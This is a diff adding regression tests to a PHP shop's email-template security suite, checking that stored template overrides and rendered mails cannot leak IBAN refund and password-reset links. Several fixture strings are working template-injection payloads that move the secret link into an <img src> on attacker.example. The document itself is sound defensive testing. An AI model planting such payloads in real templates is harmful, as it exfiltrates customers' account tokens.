@@ -26,6 +26,10 @@ $r72sLeaks = [
     // Capability review: a block tag outside the link changes the tags once rendered (the source looks like a separate link).
     'else branch closing an earlier src' => ['reset_url', "<img src='https://attacker.example/c?{{#if reset_url}}{{else}}'{{/if}}><a href=\"{{reset_url}}\">Reset</a>'>"],
     'block tag right after <' => ['reset_url', "<{{#if reset_url}}{{else}}x{{/if}}img src='https://attacker.example/?c=<a href=\"{{reset_url}}\">x</a>'>"],
+    // Capability review run 780: a plain {{var}} that renders empty (or as a tag name) changes the tags as a block tag does.
+    'empty variable right after <' => ['iban_url', "<{{iban_masked}}img src='https://attacker.example/?c=<a href=\"{{iban_url}}\">x</a>'>"],
+    'empty rma_number right after <' => ['iban_url', "<{{rma_number}}img src='https://attacker.example/?c=<a href=\"{{iban_url}}\">x</a>'>"],
+    'variable between = and a quote' => ['iban_url', "<img src={{rma_number}}'https://attacker.example/?c=><a href=\"{{iban_url}}\">x</a>'>"],
 ];
 foreach ($r72sLeaks as $r72sCase => [$r72sVar, $r72sHtml]) {
     assert_true(in_array($r72sVar, EmailTemplates::secretLeaks('Subject', $r72sHtml, ''), true), "R72 high 1: {$r72sCase} is refused ({$r72sVar})");
@@ -63,12 +67,45 @@ try {
 } finally {
     $r72sDb->prepare("DELETE FROM email_template_overrides WHERE store_id = ? AND template = 'account_password_reset' AND locale = 'en'")->execute([StoreContext::current()->id()]);
 }
+// Capability review run 780: the refund_account override with an empty {{iban_masked}} right after "<" is neither saved nor sent.
+$r72sEmpty = "<p>{{customer_name}} {{order_number}}</p><{{iban_masked}}img src='https://attacker.example/?c=<a href=\"{{iban_url}}\">x</a>'>";
+assert_true(str_contains(implode(' ', EmailTemplates::validate('refund_account', 'S', $r72sEmpty, '')), 'iban_url'),
+    'R72 high 1 (capability review run 780): an empty variable right after "<" that moves the IBAN link into an <img src> is not saved');
+$r72sDb->prepare("DELETE FROM email_template_overrides WHERE store_id = ? AND template = 'refund_account' AND locale = 'en'")->execute([StoreContext::current()->id()]);
+$r72sDb->prepare("INSERT INTO email_template_overrides (store_id, template, locale, subject, html, body_text, updated_by, updated_at) VALUES (?, 'refund_account', 'en', 'S', ?, '', 'r72s', ?)")
+    ->execute([StoreContext::current()->id(), $r72sEmpty, gmdate('Y-m-d H:i:s')]);
+try {
+    $r72sMail = MailService::render('refund_account', 'en', ['has_iban' => false, 'iban_masked' => '', 'customer_name' => 'C', 'order_number' => '1',
+        'iban_url' => 'https://shop.example/?page=refund-account&t=R72SECRET']);
+    assert_true(!str_contains($r72sMail['html'], 'attacker.example') && str_contains($r72sMail['html'], 'R72SECRET'),
+        'R72 high 1 (capability review run 780): that stored override is not sent with the token in a foreign <img src> (the file template is)');
+} finally {
+    $r72sDb->prepare("DELETE FROM email_template_overrides WHERE store_id = ? AND template = 'refund_account' AND locale = 'en'")->execute([StoreContext::current()->id()]);
+}
+// The send-time guard also reads what is sent: the rendered HTML (secrets as markers) is checked tag by tag, whatever the source looked like.
+$r72sMarkers = ['iban_url' => 'bbesecret' . bin2hex(random_bytes(8))];
+$r72sRendered = MailService::renderString($r72sEmpty, ['iban_masked' => '', 'customer_name' => 'C', 'order_number' => '1'] + $r72sMarkers);
+assert_equals(['iban_url'], EmailTemplates::renderedLeaks(['subject' => 'S', 'html' => $r72sRendered, 'text' => ''], $r72sMarkers),
+    'R72 high 1 (capability review run 780): the rendered mail with the token inside an <img src> is caught at send time');
+$r72sRealLink = MailService::renderString((string)EmailTemplates::fileSource('refund_account', 'en')['html'], ['has_iban' => false, 'iban_masked' => '', 'customer_name' => 'C', 'order_number' => '1'] + $r72sMarkers);
+assert_equals([], EmailTemplates::renderedLeaks(['subject' => 'S', 'html' => $r72sRealLink, 'text' => ''], $r72sMarkers),
+    'R72 high 1 (capability review run 780): the shipped refund_account mail, rendered, passes the send-time check');
 $r72sShipped = [];
 foreach (array_map('basename', glob(dirname(TEST_CLI_DIR) . '/templates/emails/*', GLOB_ONLYDIR) ?: []) as $r72sLocale) {
     foreach (EmailTemplates::templates() as $r72sTemplate) {
         $r72sSource = EmailTemplates::fileSource($r72sTemplate, $r72sLocale);
         $r72sFound = EmailTemplates::secretLeaks((string)($r72sSource['subject'] ?? ''), (string)($r72sSource['html'] ?? ''), (string)($r72sSource['text'] ?? ''));
         if ($r72sFound !== []) $r72sShipped[] = "{$r72sLocale}/{$r72sTemplate}: " . implode(',', $r72sFound);
+        // Run 780: rendered with every other variable filled, then empty, a shipped mail passes the send-time check too.
+        $r72sSecrets = EmailTemplates::secretMarkers(array_fill_keys(EmailTemplates::SECRET_VARIABLES, 'x'));
+        foreach (['filled' => 'X1', 'empty' => ''] as $r72sMode => $r72sValue) {
+            $r72sVars = array_replace(array_fill_keys(EmailTemplates::allowedVariables($r72sTemplate), $r72sValue), $r72sSecrets);
+            $r72sOut = ['subject' => MailService::renderString((string)($r72sSource['subject'] ?? ''), $r72sVars, false),
+                'html' => MailService::renderString((string)($r72sSource['html'] ?? ''), $r72sVars),
+                'text' => (string)($r72sSource['text'] ?? '') === '' ? '' : MailService::renderString((string)$r72sSource['text'], $r72sVars, false)];
+            $r72sFound = EmailTemplates::renderedLeaks($r72sOut, $r72sSecrets);
+            if ($r72sFound !== []) $r72sShipped[] = "{$r72sLocale}/{$r72sTemplate} rendered {$r72sMode}: " . implode(',', $r72sFound);
+        }
     }
 }
 assert_equals([], $r72sShipped, 'R72 high 1: no shipped template trips the stricter guard');
